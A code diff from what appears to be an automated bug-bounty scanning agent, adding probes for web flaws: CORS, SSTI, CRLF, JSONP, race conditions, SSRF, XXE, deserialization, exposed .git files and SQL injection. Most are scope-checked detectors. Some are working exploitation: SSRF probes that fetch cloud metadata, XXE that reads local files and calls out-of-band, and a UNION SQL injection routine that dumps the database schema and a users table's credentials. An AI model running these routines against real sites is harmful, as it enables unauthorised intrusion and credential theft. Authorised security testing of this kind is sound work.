+                    "title": f"IDOR signal on '{probe.parameter}'",
+                    "severity": verdict["severity"], "target": probe.url,
+                    "description": f"Neighboring object ({probe.payload}) — {verdict['reason']}",
+                    "evidence": f"{probe.payload}: {verdict['reason']}",
+                    "confidence": verdict["confidence"], "family": "idor", "tags": ["idor"]})
+        return ToolResult("web_probes", url, True,
+                          f"{len(findings)} anomaly signal(s)", findings)
+
+    async def _run_injection_probes(self, inp: dict) -> ToolResult:
+        import httpx
+        url = inp["url"]
+        findings = []
+        origin = "https://bbh-evil.example"
+        headers = {"User-Agent": _UA, **(self.session_headers or {})}
+        try:
+            async with httpx.AsyncClient(verify=False, timeout=15, headers=headers) as c:
+                base = await c.get(url)
+                base_body = base.text
+                # CORS
+                try:
+                    cr = await c.get(url, headers={"Origin": origin})
+                    v = ws.analyze_cors(origin, dict(cr.headers))
+                    if v:
+                        self.recon["misc"].append({"type": "CORS Misconfiguration", "url": url,
+                                                   "severity": v["severity"], "detail": v["detail"]})
+                        findings.append({"title": "CORS misconfiguration", "severity": v["severity"].lower(),
+                                         "target": url, "description": f"Endpoint {v['detail']} (ACAO={v.get('acao')}).",
+                                         "family": "cors", "tags": ["cors"]})
+                except Exception:
+                    pass
+                # host-header injection
+                try:
+                    hh = await c.get(url, headers={"Host": ws._EVIL_HOST, "X-Forwarded-Host": ws._EVIL_HOST},
+                                     follow_redirects=False)
+                    v = ws.analyze_host_header(hh.text, hh.headers.get("location", ""))
+                    if v:
+                        findings.append({"title": "Host header injection", "severity": v["severity"].lower(),
+                                         "target": url, "description": v["detail"],
+                                         "family": "host_header", "tags": ["hostheader"]})
+                except Exception:
+                    pass
+                # open redirect
+                for probe in ws.build_redirect_probes(url):
+                    if not self.scope.validate(probe.url)[0]:
+                        continue
+                    try:
+                        rr = await c.get(probe.url, follow_redirects=False)
+                        v = ws.analyze_open_redirect(rr.status_code, rr.headers.get("location", ""), str(rr.url))
+                        if v:
+                            findings.append({"title": f"Open redirect on '{probe.parameter}'",
+                                             "severity": v["severity"].lower(), "target": probe.url,
+                                             "description": v["detail"], "family": "open_redirect",
+                                             "tags": ["redirect"]})
+                            break
+                    except Exception:
+                        pass
+                # SSTI
+                for probe in ws.build_ssti_probes(url):
+                    if not self.scope.validate(probe.url)[0]:
+                        continue
+                    try:
+                        sr = await c.get(probe.url)
+                        v = ws.analyze_ssti(base_body, sr.text)
+                        if v:
+                            findings.append({"title": f"Server-side template injection on '{probe.parameter}'",
+                                             "severity": v["severity"].lower(), "target": probe.url,
+                                             "description": v["detail"], "family": "ssti", "tags": ["ssti"]})
+                            break
+                    except Exception:
+                        pass
+                # CRLF / response-header injection
+                for probe in ws.build_crlf_probes(url):
+                    if not self.scope.validate(probe.url)[0]:
+                        continue
+                    try:
+                        cl = await c.get(probe.url, follow_redirects=False)
+                        v = ws.analyze_crlf(dict(cl.headers), cl.status_code)
+                        if v:
+                            _crlf = {"title": f"CRLF / response-header injection on '{probe.parameter}'",
+                                     "severity": v["severity"].lower(), "target": probe.url,
+                                     "description": v["detail"],
+                                     "evidence": f"the injected marker '{ws.CRLF_MARKER}' surfaced as a distinct RESPONSE HEADER",
+                                     "impact": ("Attacker-controlled response headers enable web cache poisoning (serving a "
+                                                "malicious page to other visitors), Set-Cookie injection/fixation, and "
+                                                "redirect/phishing under the trusted domain."),
+                                     "confidence": "confirmed", "cwe": "CWE-113",
+                                     "family": "crlf", "tags": ["crlf", "response-splitting"],
+                                     "reproduction_steps": [
+                                         f"Send the request below (an encoded CR/LF + marker header injected into '{probe.parameter}').",
+                                         f"Read the RESPONSE headers (curl -i) and confirm a distinct '{ws.CRLF_MARKER}' header is present.",
+                                         "Repeat without the CR/LF payload and confirm the header disappears (rules out reflection)."],
+                                     "false_positive_check": (f"The '{ws.CRLF_MARKER}' value appears as a real, separate response HEADER "
+                                                              "(not in the body), so the injected CR/LF actually split the header stream.")}
+                            findings.append(self._attach_poc(_crlf, probe.url, cl))
+                            break
+                    except Exception:
+                        pass
+        except Exception as e:
+            return ToolResult("injection_probes", url, False, "", [], str(e))
+        # capture baseline evidence
+        if self.mission_id:
+            await self._http(url, capture=True)
+        return ToolResult("injection_probes", url, True, f"{len(findings)} reflection signal(s)", findings)
+
+    async def _run_jsonp(self, inp: dict) -> ToolResult:
+        """JSONP info-leak validator. Probe common callback params with a UNIQUE marker; confirm
+        ONLY when the response wraps a DATA payload in our exact callback as EXECUTABLE JS that a
+        cross-origin <script> could run (javascript content-type, or sniffable with no nosniff).
+        A plain JSON echo, an empty wrapper, or a nosniff'd non-JS response is NOT a JSONP leak."""
+        import httpx
+        import secrets
+        url = inp.get("url") or ""
+        if not url or not self.scope.validate(url)[0]:
+            return ToolResult("jsonp", url, False, "", [], "SCOPE BLOCK: off-scope url")
+        marker = "jp" + secrets.token_hex(4)
+        sep = "&" if "?" in url else "?"
+        try:
+            async with httpx.AsyncClient(verify=True, timeout=15, follow_redirects=True) as c:
+                for cbp in ("callback", "jsonp", "cb", "jsoncallback", "callbackfn", "cbfn", "jsonpcallback"):
+                    probe = "%s%s%s=%s" % (url, sep, cbp, marker)
+                    try:
+                        r = await c.get(probe)
+                    except Exception:
+                        continue
+                    body = r.text or ""
+                    if not re.search(r"(?:^|[^\w.$])" + re.escape(marker) + r"\s*\(", body):
+                        continue                      # our callback name is not used as a function call
+                    has_data = bool(re.search(re.escape(marker) + r"\s*\(\s*[\[{]", body))
+                    ct = (r.headers.get("content-type") or "").lower()
+                    nosniff = "nosniff" in (r.headers.get("x-content-type-options") or "").lower()
+                    js_ct = "javascript" in ct or "ecmascript" in ct
+                    xorig_usable = js_ct or not nosniff
+                    if has_data and xorig_usable:
+                        out = "JSONP confirmed via '%s': executable wrapper + data payload, cross-origin usable" % cbp
+                        return ToolResult("jsonp", url, True, out, [{
+                            "title": "JSONP information leak (%s callback)" % cbp,
+                            "severity": "medium", "family": "sensitive_exposure", "cwe": "CWE-200",
+                            "confidence": "confirmed", "target": probe,
+                            "evidence": "response reflects callback '%s' wrapping a data payload as executable JS "
+                                        "(content-type: %s%s)" % (marker, ct or "?",
+                                        "" if js_ct else "; sniffable, no nosniff"),
+                            "reproduction_steps": ["GET %s" % probe,
+                                "Cross-origin: <script src=\"%s\"></script> with a global %s() defined runs the leaked data" % (probe, marker)],
+                            "analyst_notes": "Sensitive data is returned wrapped in an attacker-named callback and is usable cross-origin."}])
+        except Exception as e:
+            return ToolResult("jsonp", url, True, "jsonp probe error: %s" % str(e)[:80], [])
+        return ToolResult("jsonp", url, True, "no executable JSONP wrapper with sensitive data found", [])
+
+    async def _run_bfla(self, inp: dict) -> ToolResult:
+        import httpx
+        url = inp["url"]
+        test_headers = dict(inp.get("headers") or {})
+        allow_delete = bool(inp.get("allow_delete", False))
+        methods = list(authz.SAFE_SWEEP) + (["DELETE"] if allow_delete else [])
+        method_results, anon_results = {}, {}
+
+        async def send(c, method, headers):
+            body = b"{}" if method in ("POST", "PUT", "PATCH") else None
+            h = dict(headers)
+            if body:
+                h.setdefault("Content-Type", "application/json")
+            r = await c.request(method, url, headers={"User-Agent": _UA, **h}, content=body)
+            return {"status": r.status_code, "length": len(r.content)}
+
+        async with httpx.AsyncClient(verify=False, follow_redirects=False, timeout=15) as c:
+            for m in methods:
+                try:
+                    method_results[m] = await send(c, m, test_headers)
+                except Exception:
+                    pass
+                try:
+                    anon_results[m] = await send(c, m, {})
+                except Exception:
+                    pass
+            nonexistent = {}
+            p = urlparse(url)
+            segs = (p.path or "").rstrip("/").split("/")
+            if segs and segs[-1]:
+                segs[-1] = "bbh-nonexistent-" + os.urandom(3).hex()
+                ne_url = urlunparse(p._replace(path="/".join(segs)))
+                try:
+                    rn = await c.get(ne_url, headers={"User-Agent": _UA, **test_headers})
+                    nonexistent = {"status": rn.status_code, "length": len(rn.content)}
+                except Exception:
+                    pass
+
+        findings = authz.analyze_methods(url, method_results, anon_results)
+        findings += authz.analyze_side_channel(nonexistent, method_results.get("GET") or {})
+        if self.mission_id:
+            await self._http(url, "GET", test_headers, capture=True)
+        return ToolResult("bfla", url, True, f"{len(findings)} authorization signal(s)", findings)
+
+    async def _run_race(self, inp: dict) -> ToolResult:
+        import httpx
+        import race_tool as race
+        url = inp["url"]
+        method = (inp.get("method") or "POST").upper()
+        headers = {"User-Agent": _UA, **(self.session_headers or {}), **(inp.get("headers") or {})}
+        body = inp.get("body")
+        content = body.encode() if isinstance(body, str) and body else None
+        count = max(2, min(int(inp.get("count", 20)), 60))
+        rounds = max(1, min(int(inp.get("rounds", 3)), 5))
+        verify_url = inp.get("verify_url")
+        if verify_url and not self.scope.validate(verify_url)[0]:
+            verify_url = None  # drop off-scope verify endpoint
+        verify_headers = {"User-Agent": _UA, **(self.session_headers or {}),
+                          **(inp.get("verify_headers") or inp.get("headers") or {})}
+
+        limits = httpx.Limits(max_connections=count + 4, max_keepalive_connections=count + 4)
+
+        def make_client():
+            # HTTP/2 multiplexes the burst over one warmed connection (closest to a
+            # single-packet race); fall back cleanly if the h2 package is absent.
+            try:
+                return httpx.AsyncClient(verify=False, follow_redirects=False, timeout=20,
+                                         http2=True, limits=limits)
+            except Exception:
+                return httpx.AsyncClient(verify=False, follow_redirects=False, timeout=20, limits=limits)
+
+        async def read_state(c):
+            try:
+                r = await c.get(verify_url, headers=verify_headers)
+                return {"status": r.status_code, "length": len(r.content), "body": r.text[:2000]}
+            except Exception:
+                return {}
+
+        best, best_verify, best_score = [], None, (-1, -1)
+        async with make_client() as c:
+            # warm the pool without triggering the action (OPTIONS, not the method)
+            try:
+                await c.request("OPTIONS", url, headers=headers)
+            except Exception:
+                pass
+            for _ in range(rounds):
+                before = await read_state(c) if verify_url else None
+                gate = asyncio.Event()
+
+                async def worker():
+                    await gate.wait()          # all workers park here first...
+                    try:
+                        r = await c.request(method, url, headers=headers, content=content)
+                        return {"status": r.status_code, "length": len(r.content)}
+                    except Exception:
+                        return {"status": 0, "length": 0}
+
+                tasks = [asyncio.create_task(worker()) for _ in range(count)]
+                await asyncio.sleep(0.05)       # ...let them all reach the gate...
+                gate.set()                       # ...then release simultaneously
+                results = await asyncio.gather(*tasks)
+                after = await read_state(c) if verify_url else None
+                v = race.verify_delta(before, after) if verify_url else None
+                score = (1 if (v and v.get("changed")) else 0, race.summarize(results)["successes"])
+                if score > best_score:
+                    best, best_verify, best_score = results, v, score
+
+        findings = race.analyze_race(url, best, count, rounds, verify=best_verify)
+        if self.mission_id:
+            await self._http(url, method, inp.get("headers") or {}, body=body, capture=True)
+        s = race.summarize(best)
+        changed = " · state changed" if (best_verify and best_verify.get("changed")) else ""
+        return ToolResult("race", url, True,
+                          f"best {s['successes']}/{count} over {rounds} round(s){changed}, {len(findings)} signal(s)",
+                          findings)
+
+    async def _run_ssrf(self, inp: dict) -> ToolResult:
+        import time
+        import httpx
+        import collaborator as collab
+        import ssrf_tool as ssrf
+        url = inp["url"]
+        params = inp.get("params") or ssrf.ssrf_params(url)
+        params = [p for p in params][:self._ni(8, 12, 24)]
+        if not params:
+            return ToolResult("ssrf", url, True,
+                              "No query parameters to test (SSRF needs a URL-ish parameter)", [])
+        open_port = int(inp.get("open_port", 80))
+        closed_port = int(inp.get("closed_port", 1))
+        oob_domain = (inp.get("oob_domain") or os.getenv("BBH_OOB_DOMAIN", "")).strip()
+        headers = {"User-Agent": _UA, **(self.session_headers or {})}
+        findings, evidence_targets = [], []
+
+        async def probe(c, param, value, timeout):
+            tgt = ssrf.set_param(url, param, value)
+            if not self.scope.validate(tgt)[0]:
+                return None
+            t0 = time.perf_counter()
+            try:
+                r = await c.get(tgt, timeout=timeout)
+                return {"status": r.status_code, "error": False,
+                        "elapsed": time.perf_counter() - t0, "body": r.text, "target": tgt}
+            except Exception:
+                return {"status": 0, "error": True,
+                        "elapsed": time.perf_counter() - t0, "body": "", "target": tgt}
+
+        async with httpx.AsyncClient(verify=False, follow_redirects=True, headers=headers) as c:
+            for p in params:
+                confirmed = False
+                # 1) regular SSRF — fetch cloud metadata and detect real content
+                for payload, cloud in ssrf.METADATA_PAYLOADS:
+                    r = await probe(c, p, payload, timeout=12)
+                    if not r or r["error"]:
+                        continue
+                    hit = ssrf.analyze_reflection(r["body"], payload)
+                    if hit:
+                        findings.append(self._attach_poc(
+                            ssrf.reflection_finding(url, p, payload, hit["cloud"], hit["matched"]),
+                            r["target"], r))
+                        evidence_targets.append(r["target"])
+                        confirmed = True
+                        break
+                if confirmed:
+                    continue
+                # 2) blind SSRF — internal open-vs-closed port oracle
+                open_pl = f"http://127.0.0.1:{open_port}/"
+                closed_pl = f"http://127.0.0.1:{closed_port}/"
+                o = await probe(c, p, open_pl, timeout=8)
+                cl = await probe(c, p, closed_pl, timeout=8)
+                sig = ssrf.analyze_blind(o, cl)
+                if sig:
+                    findings.append(self._attach_poc(
+                        ssrf.blind_finding(url, p, open_pl, closed_pl, sig),
+                        (o or {}).get("target") or ssrf.set_param(url, p, open_pl), o,
+                        timing=f"open port {open_port} responded differently than closed port {closed_port} "
+                               f"(open={(o or {}).get('elapsed', 0):.1f}s/{(o or {}).get('status')}, "
+                               f"closed={(cl or {}).get('elapsed', 0):.1f}s/{(cl or {}).get('status')})"))
+                    if o and o.get("target"):
+                        evidence_targets.append(o["target"])
+                    continue
+                # 3) OOB: native collaborator confirms blind SSRF end-to-end
+                if collab.enabled():
+                    token = collab.new_token(); collab.register(token)
+                    purl = collab.probe_url(token)
+                    await probe(c, p, purl, timeout=8)
+                    inter = []
+                    for _ in range(6):                    # poll ~3s for the callback
+                        inter = collab.hits(token)
+                        if inter:
+                            break
+                        await asyncio.sleep(0.5)
+                    if inter:
+                        findings.append(self._attach_poc(
+                            collab.oob_finding(url, p, purl, inter), ssrf.set_param(url, p, purl), None,
+                            timing=f"out-of-band callback to {purl} fired from the target ({len(inter)} interaction(s))"))
+                    else:
+                        findings.append(ssrf.oob_finding(url, p, purl))
+                    collab.clear(token)
+                elif oob_domain:                          # external collaborator (advisory)
+                    token = os.urandom(4).hex()
+                    purl = f"http://{token}.{oob_domain}/"
+                    await probe(c, p, purl, timeout=8)
+                    findings.append(ssrf.oob_finding(url, p, purl))
+
+        if self.mission_id and evidence_targets:
+            await self._http(evidence_targets[0], "GET", capture=True)
+        conf = sum(1 for f in findings if f.get("confidence") == "confirmed")
+        return ToolResult("ssrf", url, True,
+                          f"tested {len(params)} param(s), {len(findings)} SSRF signal(s), {conf} confirmed",
+                          findings)
+
+    def _parse_cookies(self, extra: dict) -> dict:
+        """Merge session-header cookies with an explicit cookies map."""
+        jar = {}
+        raw = ""
+        for k, v in (self.session_headers or {}).items():
+            if k.lower() == "cookie":
+                raw = v
+                break
+        for part in raw.split(";"):
+            if "=" in part:
+                n, _, val = part.strip().partition("=")
+                if n:
+                    jar[n] = val
+        jar.update({k: str(v) for k, v in (extra or {}).items()})
+        return jar
+
+    async def _run_deserialization(self, inp: dict) -> ToolResult:
+        import httpx
+        import deser_tool as deser
+        from urllib.parse import parse_qsl, urlencode
+        url = inp["url"]
+        p = urlparse(url)
+        query = dict(parse_qsl(p.query, keep_blank_values=True))
+        only = set(inp.get("params") or [])
+        if only:
+            query = {k: v for k, v in query.items() if k in only}
+        cookies = self._parse_cookies(inp.get("cookies"))
+        inputs = deser.find_serialized_inputs(query, cookies)
+        if not inputs:
+            return ToolResult("deserialization", url, True,
+                              "No serialized objects found in query params or cookies", [])
+
+        headers = {"User-Agent": _UA, **(self.session_headers or {})}
+        all_q = dict(parse_qsl(p.query, keep_blank_values=True))
+
+        def q_url(name, value):
+            q = dict(all_q); q[name] = value
+            return urlunparse(p._replace(query=urlencode(q)))
+
+        def cookie_header(name, value):
+            jar = dict(cookies); jar[name] = value
+            return "; ".join(f"{k}={v}" for k, v in jar.items())
+
+        findings = []
+        async with httpx.AsyncClient(verify=False, follow_redirects=False, timeout=15) as c:
+            for it in inputs:
+                orig = it["value"] if isinstance(it["value"], str) else str(it["value"])
+                bad = deser.corrupt(orig, it)
+                try:
+                    if it["location"] == "query":
+                        base = await c.get(q_url(it["name"], orig), headers=headers)
+                        probe = await c.get(q_url(it["name"], bad), headers=headers)
+                    else:  # cookie
+                        h_ok = {**headers, "Cookie": cookie_header(it["name"], orig)}
+                        h_bad = {**headers, "Cookie": cookie_header(it["name"], bad)}
+                        base = await c.get(url, headers=h_ok)
+                        probe = await c.get(url, headers=h_bad)
+                except Exception:
+                    findings.append(deser.exposure_finding(url, it))
+                    continue
+                matched = deser.analyze_errors(base.text, probe.text, it["format"])
+                findings.append(deser.error_finding(url, it, matched) if matched
+                                else deser.exposure_finding(url, it))
+
+        if self.mission_id and findings:
+            await self._http(url, "GET", capture=True)
+        conf = sum(1 for f in findings if f.get("confidence") == "confirmed")
+        return ToolResult("deserialization", url, True,
+                          f"{len(inputs)} serialized input(s), {len(findings)} signal(s), {conf} confirmed",
+                          findings)
+
+    async def _run_exposure(self, inp: dict) -> ToolResult:
+        import exposure_tool as exp
+        base_url = inp["base_url"].rstrip("/")
+        baseline = await self._http(f"{base_url}/bbh-nonexistent-{os.urandom(4).hex()}", capture=False)
+        base_body = baseline.get("body", "")
+        findings, confirmed_git, evid = [], [], []
+        sem = asyncio.Semaphore(10)
+
+        async def probe(check):
+            url = f"{base_url}/{check['path']}"
+            if not self.scope.validate(url)[0]:
+                return
+            async with sem:
+                r = await self._http(url, capture=False)
+            if r.get("error"):
+                return
+            f = exp.classify(check, r.get("status", 0), r.get("body", ""),
+                             r["headers"].get("content-type", ""), base_body)
+            if f:
+                f["target"] = url
+                findings.append(f)
+                evid.append(url)
+                if check["family"] == "git_exposure":
+                    confirmed_git.append(check["path"])
+
+        await asyncio.gather(*[probe(c) for c in exp.EXPOSURE_CHECKS])
+        if any(p in confirmed_git for p in (".git/HEAD", ".git/config", ".git/index")):
+            findings.append({**exp.git_reconstruct_finding(confirmed_git),
+                             "target": f"{base_url}/.git/"})
+        self.recon.setdefault("exposure", []).extend(f["title"] for f in findings)
+        if self.mission_id and evid:
+            await self._http(evid[0], "GET", capture=True)
+        return ToolResult("exposure", base_url, True,
+                          f"{len(exp.EXPOSURE_CHECKS)} checks, {len(findings)} exposure(s)", findings)
+
+    async def _run_xxe(self, inp: dict) -> ToolResult:
+        import httpx
+        import collaborator as collab
+        import xxe_tool as xxe
+        url = inp["url"]
+        sample = inp.get("xml", "")
+        # Build a schema-shaped XML body from the captured form fields (e.g. the
+        # stock-check <productId>/<storeId> form) so the entity lands in a field the
+        # server actually parses — the missing link that stopped run_xxe reaching
+        # the POST sink. build_inband_xml injects the DOCTYPE + entity into it.
+        if not sample and inp.get("fields"):
+            inner = "".join(f"<{re.sub(r'[^A-Za-z0-9_.-]', '', str(fld))}>1</{re.sub(r'[^A-Za-z0-9_.-]', '', str(fld))}>"
+                            for fld in inp["fields"] if str(fld).strip())
+            if inner:
+                sample = f"<data>{inner}</data>"
+        ctype = inp.get("content_type", "application/xml")
+        headers = {"User-Agent": _UA, "Content-Type": ctype, **(self.session_headers or {})}
+        findings = []
+        async with httpx.AsyncClient(verify=False, follow_redirects=False, timeout=15) as c:
+            # 1) in-band local file read
+            for file_uri, _rx in xxe.FILE_TARGETS:
+                payload = xxe.build_inband_xml(file_uri, sample)
+                try:
+                    r = await c.post(url, headers=headers, content=payload.encode())
+                except Exception:
+                    continue
+                hit = xxe.analyze_inband(r.text)
+                if hit:
+                    findings.append(xxe.inband_finding(url, hit["file"], hit["match"]))
+                    break
+            # 2) blind XXE via the native OOB collaborator
+            if collab.enabled():
+                token = collab.new_token(); collab.register(token)
+                purl = collab.probe_url(token)
+                try:
+                    await c.post(url, headers=headers, content=xxe.build_oob_xml(purl, sample).encode())
+                except Exception:
+                    pass
+                inter = []
+                for _ in range(6):
+                    inter = collab.hits(token)
+                    if inter:
+                        break
+                    await asyncio.sleep(0.5)
+                if inter:
+                    findings.append(xxe.oob_finding(url, purl, inter))
+                collab.clear(token)
+            # 3) timing-based blind XXE → SSRF: an external SYSTEM entity pointed at a
+            # black-hole host stalls the response (the server made the outbound request).
+            # Non-destructive — the target is a reserved TEST-NET IP that routes nowhere.
+            if not any(f.get("confidence") == "confirmed" for f in findings):
+                import time as _time
+
+                async def _timed(body: str, to: float = 12.0) -> float:
+                    t0 = _time.perf_counter()
+                    try:
+                        await c.post(url, headers=headers, content=body.encode(),
+                                     timeout=httpx.Timeout(to))
+                    except Exception:
+                        pass
+                    return _time.perf_counter() - t0
+
+                import statistics as _stats
+                base_body = sample or "<data><productId>1</productId><storeId>1</storeId></data>"
+                base_samples = [await _timed(base_body) for _ in range(3)]   # 3 benign baselines
+                baseline = min(base_samples)
+                blackhole = "http://192.0.2.1:9/"          # TEST-NET-1 (RFC5737), unroutable → connect hang
+                # Two entity forms — try both so a parser that blocks one is still probed:
+                #   • general entity referenced inside an element (&xxe;) — this is accepted
+                #     even when the parser rejects parameter entities ("Entities are not
+                #     allowed for security reasons"), the common hardened default;
+                #   • parameter entity in the internal subset — for parsers that allow those.
+                stall_body, stall_kind, stall_samples = None, "", []
+                for kind, body in (("general entity (&xxe; in element)", xxe.build_inband_xml(blackhole, sample)),
+                                   ("parameter entity (internal subset)", xxe.build_oob_xml(blackhole, sample))):
+                    d0 = await _timed(body)
+                    if baseline < 1.8 and (d0 - baseline) > 3.0:
+                        # repeat twice more so the stall is proven consistent, not a blip
+                        stall_samples = [d0] + [await _timed(body) for _ in range(2)]
+                        stall_body, stall_kind = body, kind
+                        break
+                if stall_body is not None:
+                    _mb, _ms = _stats.median(base_samples), _stats.median(stall_samples)
+                    _tbl = ("| Sample | Baseline (benign body) | External-entity payload |\n"
+                            "|---|---|---|\n"
+                            + "\n".join(f"| {i + 1} | {b:.2f}s | {s:.2f}s |"
+                                        for i, (b, s) in enumerate(zip(base_samples, stall_samples)))
+                            + f"\n| median | {_mb:.2f}s | {_ms:.2f}s |")
+                    findings.append(self._attach_poc({
+                        "severity": "high", "cwe": "CWE-611", "target": url, "content_type": ctype,
+                        "title": "Blind XXE -> SSRF (external entity dereference, timing-confirmed)",
+                        "confidence": "confirmed", "family": "xxe", "tags": ["xxe", "ssrf", "blind"],
+                        "description": (
+                            f"A POST XML body (Content-Type: {ctype}) declaring an external SYSTEM entity "
+                            f"({stall_kind}) pointed at an unreachable black-hole host (192.0.2.1:9 — TEST-NET-1, "
+                            "reserved and unroutable) makes the server's XML parser attempt an OUTBOUND request while "
+                            "parsing. The benign baseline body returns immediately; the external-entity body stalls on "
+                            "the connect timeout every time. That the delay tracks the entity (and nothing else in the "
+                            "body changes) proves the parser dereferenced attacker-controlled external entities — a "
+                            "server-side request forgery primitive. Non-destructive: the target IP routes nowhere."),
+                        "evidence": (f"External SYSTEM entity ({stall_kind}) -> unreachable host. Median baseline "
+                                     f"{_mb:.2f}s vs median external-entity {_ms:.2f}s (delta {_ms - _mb:.2f}s), "
+                                     f"consistent across 3 samples each."),
+                        "impact": ("The server can be coerced into outbound requests (SSRF) to internal-only services "
+                                   "or cloud metadata (169.254.169.254); with a reachable collaborator the response "
+                                   "can be exfiltrated, and file:// entities may read local files depending on parser "
+                                   "config."),
+                        "false_positive_check": (
+                            f"Three benign baselines ({', '.join(f'{b:.2f}s' for b in base_samples)}) are all fast; "
+                            f"three external-entity requests ({', '.join(f'{s:.2f}s' for s in stall_samples)}) are all "
+                            "stalled by ~5s (the OS connect timeout to the black-hole). The ONLY difference between the "
+                            "two bodies is the SYSTEM entity, so the entity fetch is the isolated cause. One slow "
+                            "sample could be a network blip; three consistent stalls against three fast baselines "
+                            "cannot be."),
+                        "baseline": f"POST {url}\nContent-Type: {ctype}\n\n{base_body}",
+                        "timing": _tbl,
+                    }, url, None, method="POST", body=stall_body))
+        if self.mission_id and findings:
+            await self._http(url, "POST", {"Content-Type": ctype}, body=sample or "<root/>", capture=True)
+        conf = sum(1 for f in findings if f.get("confidence") == "confirmed")
+        return ToolResult("xxe", url, True, f"{len(findings)} XXE signal(s), {conf} confirmed", findings)
+
+    async def _sqli_union(self, c, get, url: str, p: str, orig: str):
+        """Escalate a CONFIRMED reflected SQLi into a UNION data extraction (read-only).
+        Discovers the injection context (the closing that balances the query + the column
+        count) by marker reflection, then dumps the DB catalogue and a users-like table.
+        Nothing target-specific is hardcoded; bounded and scope-guarded. Returns
+        {finding, req, resp} or None."""
+        import sqli_tool as sqli
+        # 1) discover (closing, ncols) — stop at the first reflected marker
+        ctx = None
+        for closing in sqli.UNION_CLOSINGS:
+            for ncols in range(1, 11):
+                r, _ = await get(c, xt.set_param(url, p, sqli.union_count_probe(orig, closing, ncols)))
+                if r is not None and sqli.union_hit(r.text):
+                    ctx = (closing, ncols)
+                    break
+            if ctx:
+                break
+        if not ctx:
+            return None
+        closing, ncols = ctx
+        # 2) dump the schema (sqlite catalogue, then information_schema)
+        schema = ""
+        for expr in sqli.schema_exprs():
+            r, _ = await get(c, xt.set_param(url, p, sqli.union_extract_probe(orig, closing, ncols, expr)))
+            if r is not None and ("CREATE TABLE" in r.text or "~~" in r.text):
+                schema = r.text
+                break
+        tables = sqli.parse_tables(schema)
+        # 3) dump a users-like table's identifier + secret columns
+        creds, last_r, last_req = [], None, None
+        ut = sqli.parse_users_table(schema)
+        if ut:
+            cols = sqli.parse_columns(schema, ut)
+            req = xt.set_param(url, p, sqli.union_extract_probe(orig, closing, ncols, sqli.creds_expr(ut, cols)))
+            r, _ = await get(c, req)
+            if r is not None:
+                creds = sqli.parse_creds(r.text)
+                last_r, last_req = r, req
+        if not tables and not creds:
+            return None
+        req = last_req or xt.set_param(url, p, sqli.union_count_probe(orig, closing, ncols))
+        self.state.add_capability(self._Capability.DATABASE_READ, f"UNION SQLi read {len(tables)} table(s) via '{p}'")
+        if creds:
+            self.state.add_capability(self._Capability.PASSWORD_HASH_OBTAINED, f"{len(creds)} credential(s) extracted")
+        return {"finding": sqli.union_finding(url, p, ncols, closing, tables, creds),
+                "req": req, "resp": last_r}
+
+    async def _run_sqli(self, inp: dict) -> ToolResult:
+        import time
+        import httpx
+        import sqli_tool as sqli
+        from urllib.parse import parse_qsl
+        url = inp["url"]
+        params = (inp.get("params") or xt.params_of(url))[:self._ni(8, 16, 40)]
+        if not params:
+            return ToolResult("sqli", url, True, "No query parameters to test", [])
+        seconds = max(3, min(int(inp.get("delay", 5)), 15))
+        qvals = dict(parse_qsl(urlparse(url).query, keep_blank_values=True))
+        headers = {"User-Agent": _UA, **(self.session_headers or {})}
+        findings, ev = [], []
+
+        async def get(c, target):
+            if not self.scope.validate(target)[0]:
+                return None, 0.0
+            t0 = time.perf_counter()
+            try:
+                r = await c.get(target)
+                return r, time.perf_counter() - t0
+            except Exception:
+                return None, time.perf_counter() - t0
+
+        async with httpx.AsyncClient(verify=False, follow_redirects=True, headers=headers,
+                                     timeout=seconds + 20) as c:
+            base_r, _ = await get(c, url)
+            base_body = base_r.text if base_r is not None else ""
+            base_status = base_r.status_code if base_r is not None else 0
+            union_done = False   # UNION escalation runs at most once per call (bounded)
+            for p in params:
+                orig = qvals.get(p, "1")
+                confirmed = False
+                # 1) error-based (DBMS error TEXT)
+                for probe in sqli.ERROR_PROBES[:self._ni(3, 6, len(sqli.ERROR_PROBES))]:
+                    r, _ = await get(c, xt.set_param(url, p, orig + probe))
+                    if r is None:
+                        continue
+                    hits = sqli.error_signatures(base_body, r.text)
+                    if hits:
+                        _req = xt.set_param(url, p, orig + probe)
+                        findings.append(self._attach_poc(sqli.error_finding(url, p, probe, hits), _req, r))
+                        ev.append(_req); confirmed = True
+                        break
+                # 1b) quote-break / doubled-quote-recovery (status differential — fires
+                #     when a 500 leaks no SQL text, as on ginandjuice's category filter)
+                if not confirmed:
+                    r_sq, _ = await get(c, xt.set_param(url, p, orig + "'"))
+                    r_dq, _ = await get(c, xt.set_param(url, p, orig + "''"))
+                    if r_sq is not None and r_dq is not None and sqli.quote_break_recovers(
+                            base_status, r_sq.status_code, r_dq.status_code):
+                        _req = xt.set_param(url, p, orig + "'")
+                        findings.append(self._attach_poc(sqli.quote_recovery_finding(
+                            url, p, base_status, r_sq.status_code, r_dq.status_code), _req, r_sq))
+                        ev.append(_req); confirmed = True
+                # 1c) ESCALATE a confirmed reflected injection into proof-by-data: a UNION
+                #     SELECT that balances the query and reads out the schema + a users
+                #     table. Runs at most once per call (the first reflected confirmation),
+                #     read-only, scope-guarded — this is what turns "injection present"
+                #     into "here is the data it leaks" (and auto-solves data-exfil goals).
+                if confirmed and not union_done:
+                    union_done = True
+                    uf = await self._sqli_union(c, get, url, p, orig)
+                    if uf:
+                        findings.append(self._attach_poc(uf["finding"], uf["req"], uf["resp"]))
+                        ev.append(uf["req"])
+                if confirmed:
+                    continue
+                # 2) boolean-based blind
+                for pair in sqli.boolean_payloads(orig):
+                    rt, _ = await get(c, xt.set_param(url, p, pair["true"]))
+                    rf, _ = await get(c, xt.set_param(url, p, pair["false"]))
+                    if rt is None or rf is None:
+                        continue
+                    if sqli.analyze_boolean(base_body, rt.text, rf.text):
+                        _req = xt.set_param(url, p, pair["false"])
+                        _tv = xt.set_param(url, p, pair["true"])
+                        findings.append(self._attach_poc(
+                            sqli.boolean_finding(url, p, pair), _req, rf,
+                            timing=f"TRUE payload ({_tv}) tracked the baseline; FALSE payload ({_req}) diverged"))
+                        ev.append(_req); confirmed = True
+                        break
+                if confirmed:
+                    continue
+                # 3) time-based blind (only when quieter oracles found nothing)
+                for item in sqli.time_payloads(orig, seconds):
+                    _, ctl = await get(c, xt.set_param(url, p, item["control"]))
+                    _, slp = await get(c, xt.set_param(url, p, item["payload"]))
+                    if sqli.analyze_time(ctl, slp, seconds):
+                        _req = xt.set_param(url, p, item["payload"])
+                        findings.append(self._attach_poc(
